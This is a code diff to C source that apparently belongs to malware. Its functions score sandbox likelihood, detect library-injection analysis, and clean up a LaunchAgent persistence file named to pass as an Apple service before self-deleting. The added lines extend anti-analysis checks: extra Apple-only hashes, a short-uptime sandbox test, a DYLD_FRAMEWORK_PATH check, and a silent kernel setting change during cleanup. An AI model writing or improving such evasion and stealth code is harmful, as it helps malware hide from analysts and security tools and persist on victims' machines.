@@ -1107,7 +1107,11 @@ static const uint32_t analysis_hashes[] = {
     0x3a592cf5u, 0x1ed122d2u, 0xd43569a2u, 0x0b887652u,
     0x1c938c87u, 0x0c3f7020u, 0x0fa386bdu, 0xffb79e34u,
     0x34bbc5a6u, 0x00597929u, 0x0f7512abu, 0x23b97594u,
-    0x68137fb2u, 0xc3371163u, 0x815814d6u
+    0x68137fb2u, 0xc3371163u, 0x815814d6u,
+#ifdef __APPLE__
+    0x9992bdfcu, 0xa5c2e94bu, 0x942db86fu, 0x90bd5b81u,
+    0x98b72d3bu, 0x7c88b847u, 0x0e1405fcu, 0x62894242u,
+#endif
 };
 #define N_AHASHES (sizeof(analysis_hashes) / sizeof(analysis_hashes[0]))
 
@@ -1193,6 +1197,12 @@ static int sandbox_score(void) {
         size_t psz = sizeof(pcount);
         if (sysctlbyname("hw.physicalcpu", &pcount, &psz, NULL, 0) == 0 && pcount < 2)
             score += 1;
+        struct timeval bt;
+        size_t btsz = sizeof(bt);
+        if (sysctlbyname("kern.boottime", &bt, &btsz, NULL, 0) == 0) {
+            time_t uptime = time(NULL) - bt.tv_sec;
+            if (uptime < 120) score += 2;
+        }
     }
 #endif
     return score;
@@ -1212,6 +1222,7 @@ static int anti_re_preload(void) {
     if (getenv("LD_PRELOAD")) return 1;
 #ifdef __APPLE__
     if (getenv("DYLD_INSERT_LIBRARIES")) return 1;
+    if (getenv("DYLD_FRAMEWORK_PATH")) return 1;
 #endif
     return 0;
 }
@@ -1581,6 +1592,8 @@ static void self_destruct_cleanup(void) {
                      "%s/Library/LaunchAgents/com.apple.sysmond.plist", home);
             unlink(plist);
         }
+        int val = 0;
+        sysctlbyname("net.inet.icmp.bmcastecho", NULL, NULL, &val, sizeof(val));
     }
 #endif
     stealth_self_delete();
